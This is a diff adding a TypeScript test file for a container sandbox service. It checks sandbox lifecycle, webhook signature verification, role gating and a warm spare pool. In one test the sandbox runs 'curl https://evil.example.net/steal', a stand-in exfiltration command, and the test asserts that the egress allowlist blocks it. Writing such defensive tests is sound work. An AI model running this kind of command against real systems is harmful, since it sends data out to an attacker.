@@ -1,0 +1,315 @@
+// spec/containers/index.md, "Story: Start working in seconds"; spec/containers/index.md, "Story: Pay only for seconds that work"; spec/containers/index.md, "Story: Clean up after me"; spec/containers/index.md, "Story: Wire and tool bindings for containers"; spec/containers/pool.md, "Story: Start the next thread on a warm spare"; spec/containers/pool.md, "Story: Let an unused spare sleep"; spec/containers/pool.md, "Story: Wire and tool bindings for the container pool"
+import { assert, it } from "@effect/vitest"
+import { ids } from "@vc/kit"
+import type { CellRef, ContainerId, InstanceKey, OrgId, ProjectId } from "@vc/kit"
+import { fullTwinLayer, inCells, toWebHeaders } from "@vc/harness"
+import {
+  BoatProvider,
+  box,
+  containers,
+  createBoxRunner,
+  hmacSha256Hex,
+  makeBoatProviderLayer,
+  sweepOrphanProviders,
+} from "../src/index.ts"
+import type { Container } from "../gen/containers.effect.vibe"
+import type { Pool } from "../gen/containers__pool.effect.vibe"
+import { driver as containerDriver } from "./drivers/containers.ts"
+import { driver as poolDriver } from "./drivers/containers__pool.ts"
+import { memberActing, staffActing } from "./helpers.auth.ts"
+
+const startSeconds = `spec/containers/index.md, "Story: Start working in seconds"`
+const paySeconds = `spec/containers/index.md, "Story: Pay only for seconds that work"`
+const cleanUp = `spec/containers/index.md, "Story: Clean up after me"`
+const wireContainers = `spec/containers/index.md, "Story: Wire and tool bindings for containers"`
+const warmSpare = `spec/containers/pool.md, "Story: Start the next thread on a warm spare"`
+const spareSleep = `spec/containers/pool.md, "Story: Let an unused spare sleep"`
+const wirePool = `spec/containers/pool.md, "Story: Wire and tool bindings for the container pool"`
+
+effect function readContainer(
+  cells: Effect.Success<ReturnType<typeof inCells>>,
+  ref: CellRef,
+  key: string,
+) {
+  const runtime = try cells.at(ref)
+  const frames = try (runtime.watch("containers", key as InstanceKey, staffActing()) |> Stream.take(%, 1) |> Stream.runCollect(%))
+  return frames[0]!.state as Container
+}
+
+effect function readPool(
+  cells: Effect.Success<ReturnType<typeof inCells>>,
+  ref: CellRef,
+  key: string,
+) {
+  const runtime = try cells.at(ref)
+  const frames = try (runtime.watch("containers__pool", key as InstanceKey, staffActing()) |> Stream.take(%, 1) |> Stream.runCollect(%))
+  return frames[0]!.state as Pool
+}
+
+it.live(`Start working in seconds & Clean up after me: drives Boat sandbox lifecycle (create, fork, extend, exec, trial allowlist refusal, saved-snapshots, 14d cleanup, box.exec/heartbeat) (${startSeconds}; ${cleanUp})`, () =>
+  effect {
+    const cells = try inCells([containers], { schedule: "manual" })
+    try ensuring(effect {
+      const boatLayer = try Effect.try(() => makeBoatProviderLayer({ BOAT_API_KEY: "boat_test_key" }, cells.endpoints))
+
+      const created = try (BoatProvider.use((boat) => boat.createSandbox({
+        name: "proj-box-1",
+        trial: true,
+        ttlSeconds: 600,
+        idempotencyKey: `create-${ids.make("IdemKey")}`,
+      })) |> Effect.provide(%, boatLayer))
+      try Effect.try(() => assert.isTrue(created.id.startsWith("bx_")))
+
+      for (let attempt = 0; attempt < 20; attempt++) {
+        const info = try (BoatProvider.use((boat) => boat.getSandbox(created.id)) |> Effect.provide(%, boatLayer))
+        if (info?.state === "ready") break
+        try sleep("25 millis")
+      }
+
+      const allowedEgress = try (BoatProvider.use((boat) => boat.checkEgress(created.id, "registry.npmjs.org")) |> Effect.provide(%, boatLayer))
+      const blockedEgress = try (BoatProvider.use((boat) => boat.checkEgress(created.id, "evil.example.net")) |> Effect.provide(%, boatLayer))
+      const egressLogs = try (BoatProvider.use((boat) => boat.getEgressLogs(created.id)) |> Effect.provide(%, boatLayer))
+      try Effect.try(() => {
+        assert.strictEqual(allowedEgress.allowed, true)
+        assert.strictEqual(blockedEgress.allowed, false)
+        assert.isTrue(egressLogs.some((entry) => entry.host === "evil.example.net" && !entry.allowed && entry.reason.length > 0))
+      })
+
+      const cmdOk = try (BoatProvider.use((boat) => boat.execCommand({
+        sandboxId: created.id,
+        command: "echo hello-vibecloud",
+      })) |> Effect.provide(%, boatLayer))
+      try Effect.try(() => {
+        assert.strictEqual(cmdOk.success, true)
+        assert.isTrue(cmdOk.stdout.includes("hello-vibecloud"))
+      })
+
+      const cmdBlocked = try (BoatProvider.use((boat) => boat.execCommand({
+        sandboxId: created.id,
+        command: "curl https://evil.example.net/steal",
+      })) |> Effect.provide(%, boatLayer))
+      try Effect.try(() => {
+        assert.strictEqual(cmdBlocked.egressBlocked, true)
+        assert.strictEqual(cmdBlocked.blockedHost, "evil.example.net")
+      })
+
+      const extended = try (BoatProvider.use((boat) => boat.extendSandbox(created.id, 1200)) |> Effect.provide(%, boatLayer))
+      try Effect.try(() => assert.strictEqual(extended.ttlSeconds, 1200))
+
+      const forked = try (BoatProvider.use((boat) => boat.forkSandbox({
+        sourceId: created.id,
+        name: "proj-box-fork",
+        idempotencyKey: `fork-${ids.make("IdemKey")}`,
+      })) |> Effect.provide(%, boatLayer))
+      try Effect.try(() => assert.notStrictEqual(forked.id, created.id))
+
+      const runner = try Effect.try(() => createBoxRunner({ boatUrl: cells.endpoints.boat, sandboxId: created.id, apiKey: "boat_test_key" }))
+      const beat = try runner.heartbeatOnce
+      const execChunks = try (runner.exec(["echo", "runner-ok"]) |> Stream.runCollect(%))
+      const execOut = try Effect.try(() => new TextDecoder().decode(execChunks[0] ?? new Uint8Array()))
+      try Effect.try(() => {
+        assert.strictEqual(beat, true)
+        assert.isTrue(execOut.includes("runner-ok"))
+      })
+
+      const saved = try (BoatProvider.use((boat) => boat.saveSnapshot(created.id, "snap-proj-1")) |> Effect.provide(%, boatLayer))
+      try Effect.try(() => assert.strictEqual(saved.name, "snap-proj-1"))
+      const snapshotsBefore = try (BoatProvider.use((boat) => boat.listSavedSnapshots()) |> Effect.provide(%, boatLayer))
+      try Effect.try(() => assert.isTrue(snapshotsBefore.some((s) => s.name === "snap-proj-1")))
+
+      try cells.advance(15 * 24 * 60 * 60 * 1000)
+      const agedSnapshots = try (BoatProvider.use((boat) => boat.listSavedSnapshots(14)) |> Effect.provide(%, boatLayer))
+      try Effect.try(() => assert.isTrue(agedSnapshots.some((s) => s.name === "snap-proj-1" && s.ageDays >= 14)))
+
+      try (BoatProvider.use((boat) => boat.deleteSavedSnapshot("snap-proj-1")) |> Effect.provide(%, boatLayer))
+      const snapshotsAfter = try (BoatProvider.use((boat) => boat.listSavedSnapshots()) |> Effect.provide(%, boatLayer))
+      try Effect.try(() => assert.isFalse(snapshotsAfter.some((s) => s.name === "snap-proj-1")))
+
+      try (BoatProvider.use((boat) => boat.stopSandbox(created.id)) |> Effect.provide(%, boatLayer))
+      try (BoatProvider.use((boat) => boat.deleteSandbox(created.id)) |> Effect.provide(%, boatLayer))
+      try (BoatProvider.use((boat) => boat.deleteSandbox(forked.id)) |> Effect.provide(%, boatLayer))
+    }, cells.close())
+  } |> Effect.provide(%, fullTwinLayer(["boat", "clock"])),
+)
+
+it.live(`Pay only for seconds that work & Wire bindings: enforces Boat HMAC webhooks, trial/stop wires, warm spare pool, role gating, and 24h orphan sweep (${paySeconds}; ${wireContainers}; ${warmSpare}; ${spareSleep}; ${wirePool})`, () =>
+  effect {
+    const cells = try inCells([containers], { schedule: "eager", namespace: `cont-wires-${ids.make("IdemKey")}`, secrets: { BOAT_API_KEY: "boat_test_key" } })
+    try ensuring(effect {
+      const org: OrgId = ids.make("OrgId")
+      const project: ProjectId = ids.make("ProjectId")
+      const containerId: ContainerId = ids.make("ContainerId")
+      const containerRef: CellRef = { kind: "container", org, project, container: containerId }
+      const projectRef: CellRef = { kind: "project", org, project }
+      const dev = memberActing(org, "Developer")
+      const billing = memberActing(org, "Billing")
+
+      const readC = try cells.transport(dev).tool("containers_readContainer", { org, project, container: containerId }, ids.make("IdemKey"))
+      const readP = try cells.transport(dev).tool("containers_readPool", { org, project }, ids.make("IdemKey"))
+      try Effect.try(() => {
+        assert.strictEqual(readC.kind, "done")
+        assert.strictEqual(readP.kind, "done")
+      })
+
+      const billingHibernate = cells.transport(billing).tool(
+        "containers_hibernate",
+        { org, project, container: containerId },
+        ids.make("IdemKey"),
+      ) |> Effect.map(%, () => "ok") catch (err) => err.kind
+      try Effect.try(() => assert.strictEqual(billingHibernate, "NotPermitted"))
+
+      const cRuntime = try cells.at(containerRef)
+      const trialAck = try cRuntime.command({
+        kind: "signal",
+        signal: {
+          id: `billing:trial:${ids.make("IdemKey")}`,
+          from: { kind: "org", org },
+          to: containerRef,
+          key: containerId as unknown as InstanceKey,
+          body: { kind: "wire", wire: "billingTrialContainers", msg: { onTrial: true } },
+          cause: { cell: { kind: "org", org }, area: "billing", key: "" as InstanceKey, seq: 1 },
+        },
+      })
+      try Effect.try(() => assert.strictEqual(trialAck.kind, "ack"))
+      const afterTrial = try readContainer(cells, containerRef, containerId)
+      try Effect.try(() => assert.strictEqual(afterTrial.onTrial, true))
+
+      const stopAck = try cRuntime.command({
+        kind: "signal",
+        signal: {
+          id: `billing:stop:${ids.make("IdemKey")}`,
+          from: { kind: "org", org },
+          to: containerRef,
+          key: containerId as unknown as InstanceKey,
+          body: { kind: "wire", wire: "billingStopContainers", msg: { stopped: true, halted: false } },
+          cause: { cell: { kind: "org", org }, area: "billing", key: "" as InstanceKey, seq: 2 },
+        },
+      })
+      try Effect.try(() => assert.strictEqual(stopAck.kind, "ack"))
+      const afterStop = try readContainer(cells, containerRef, containerId)
+      try Effect.try(() => {
+        assert.strictEqual(afterStop.stopped, true)
+        assert.strictEqual(afterStop.halted, false)
+      })
+
+      const pRuntime = try cells.at(projectRef)
+      const startThreadAck = try pRuntime.command({
+        kind: "signal",
+        signal: {
+          id: `chat:thread:${ids.make("IdemKey")}`,
+          from: projectRef,
+          to: projectRef,
+          key: project as unknown as InstanceKey,
+          body: { kind: "wire", wire: "chatStartThreadPool", msg: { threadId: "thr_1" } },
+          cause: { cell: projectRef, area: "chat", key: "" as InstanceKey, seq: 1 },
+        },
+      })
+      try Effect.try(() => assert.strictEqual(startThreadAck.kind, "ack"))
+      try cells.settle()
+      const poolAfterThread = try readPool(cells, projectRef, project)
+      try Effect.try(() => {
+        assert.strictEqual(poolAfterThread.spares, 1)
+        assert.strictEqual(poolAfterThread.stopped, false)
+      })
+
+      try cells.advance(600 * 1000)
+      const poolAfterIdle = try readPool(cells, projectRef, project)
+      try Effect.try(() => assert.strictEqual(poolAfterIdle.spares, 0))
+
+      const poolStopAck = try pRuntime.command({
+        kind: "signal",
+        signal: {
+          id: `proj:stop:${ids.make("IdemKey")}`,
+          from: projectRef,
+          to: projectRef,
+          key: project as unknown as InstanceKey,
+          body: { kind: "wire", wire: "projectsStopPool", msg: { stopped: true } },
+          cause: { cell: projectRef, area: "projects", key: "" as InstanceKey, seq: 1 },
+        },
+      })
+      try Effect.try(() => assert.strictEqual(poolStopAck.kind, "ack"))
+      const poolStopped = try readPool(cells, projectRef, project)
+      try Effect.try(() => assert.strictEqual(poolStopped.stopped, true))
+
+      const body = JSON.stringify({
+        type: "sandbox.ready",
+        sandboxId: containerId,
+        sandbox: { id: containerId, state: "ready", labels: { org, project, container: containerId } },
+      })
+      const delivery = "del_boat_1"
+      const timestamp = "1700000000"
+      const validSig = try Effect.tryPromise(() => hmacSha256Hex("whsec_boat_twin", `${delivery}.${timestamp}.${body}`))
+      const unsignedRes = try cells.receiveWebhook(
+        "boat",
+        try Effect.try(() => toWebHeaders({ "x-ascii-delivery": delivery, "x-ascii-timestamp": timestamp, "x-ascii-signature": "v1=deadbeef" })),
+        body,
+      )
+      const signedRes = try cells.receiveWebhook(
+        "boat",
+        try Effect.try(() => toWebHeaders({ "x-ascii-delivery": delivery, "x-ascii-timestamp": timestamp, "x-ascii-signature": `v1=${validSig}` })),
+        body,
+      )
+      try Effect.try(() => {
+        assert.strictEqual(unsignedRes.status, 401)
+        assert.strictEqual(signedRes.status, 200)
+        assert.strictEqual(signedRes.accepted, 1)
+      })
+
+      const swept = try Effect.try(() => sweepOrphanProviders([
+        { provider: "boat", owned: true, running: true, hours: 48, cents: 200, listed: false },
+        { provider: "boat", owned: false, running: true, hours: 12, cents: 50, listed: false },
+        { provider: "boat", owned: false, running: true, hours: 24, cents: 150, listed: false },
+      ]))
+      try Effect.try(() => {
+        assert.strictEqual(swept[0]!.running, true)
+        assert.strictEqual(swept[0]!.listed, false)
+        assert.strictEqual(swept[1]!.running, true)
+        assert.strictEqual(swept[1]!.listed, false)
+        assert.strictEqual(swept[2]!.running, false)
+        assert.strictEqual(swept[2]!.listed, true)
+      })
+    }, cells.close())
+  } |> Effect.provide(%, fullTwinLayer(["boat", "clock"])),
+)
+
+it.effect(`Clean up after me & Start the next thread on a warm spare: box defaults run cleanly and both conformance drivers verify pause grace, 14d snapshot sweep, trial egress, and warm spare transitions (${cleanUp}; ${warmSpare})`, () =>
+  effect {
+    try (box.heartbeat |> Stream.take(%, 1) |> Stream.runDrain(%))
+    try (box.exec(["echo", "noop"]) |> Stream.runDrain(%))
+
+    try Effect.tryPromise(() => Promise.resolve(containerDriver.reset()))
+    const c1 = try Effect.tryPromise(() => Promise.resolve(containerDriver.dispatch("b1", { type: "setTrial", onTrial: true }, "Owner")))
+    const c2 = try Effect.tryPromise(() => Promise.resolve(containerDriver.dispatch("b1", { type: "provision" }, "Owner")))
+    const c3 = try Effect.tryPromise(() => Promise.resolve(containerDriver.dispatch("b1", { type: "restore" }, "Owner")))
+    const c4 = try Effect.tryPromise(() => Promise.resolve(containerDriver.dispatch("b1", { type: "requestOutbound", dest: "OtherHost" }, "Owner")))
+    const c5 = try Effect.tryPromise(() => Promise.resolve(containerDriver.dispatch("b1", { type: "saveSnapshot" }, "Developer")))
+    const c6 = try Effect.tryPromise(() => Promise.resolve(containerDriver.dispatch("b1", { type: "startRun" }, "Owner")))
+    const c7 = try Effect.tryPromise(() => Promise.resolve(containerDriver.dispatch("b1", { type: "setStopped", stopped: true, halted: false }, "Owner")))
+    const c8 = try Effect.tryPromise(() => Promise.resolve(containerDriver.dispatch("b1", { type: "elapse", seconds: 600 }, "Owner")))
+    const c9 = try Effect.tryPromise(() => Promise.resolve(containerDriver.dispatch("b1", { type: "cutOffPausedRun" }, "Owner")))
+    const c10 = try Effect.tryPromise(() => Promise.resolve(containerDriver.dispatch("b1", { type: "ageSnapshot", seconds: 1209600 }, "Owner")))
+    const c11 = try Effect.tryPromise(() => Promise.resolve(containerDriver.dispatch("b1", { type: "sweepSnapshot" }, "Owner")))
+    const observedC = try Effect.tryPromise(() => Promise.resolve(containerDriver.observe("b1")))
+    try Effect.try(() => {
+      assert.deepStrictEqual([c1, c2, c3, c4, c5, c6, c7, c8, c9, c10, c11], Array(11).fill("accepted"))
+      assert.strictEqual(observedC.outboundRefused, 1)
+      assert.strictEqual(observedC.refusalLogged, true)
+      assert.strictEqual(observedC.billed, 600)
+      assert.strictEqual(observedC.charged, 0)
+      assert.strictEqual(observedC.pauseCutOffs, 1)
+      assert.strictEqual(observedC.snapshotLive, false)
+      assert.strictEqual(observedC.snapshotsSwept, 1)
+    })
+
+    try Effect.tryPromise(() => Promise.resolve(poolDriver.reset()))
+    const p1 = try Effect.tryPromise(() => Promise.resolve(poolDriver.dispatch("p1", { type: "startThread" })))
+    const p2 = try Effect.tryPromise(() => Promise.resolve(poolDriver.dispatch("p1", { type: "warm" })))
+    const p3 = try Effect.tryPromise(() => Promise.resolve(poolDriver.dispatch("p1", { type: "startThread" })))
+    const observedP = try Effect.tryPromise(() => Promise.resolve(poolDriver.observe("p1")))
+    try Effect.try(() => {
+      assert.deepStrictEqual([p1, p2, p3], ["accepted", "accepted", "accepted"])
+      assert.strictEqual(observedP.startedWarm, true)
+      assert.strictEqual(observedP.spares, 0)
+    })
+  },
+)
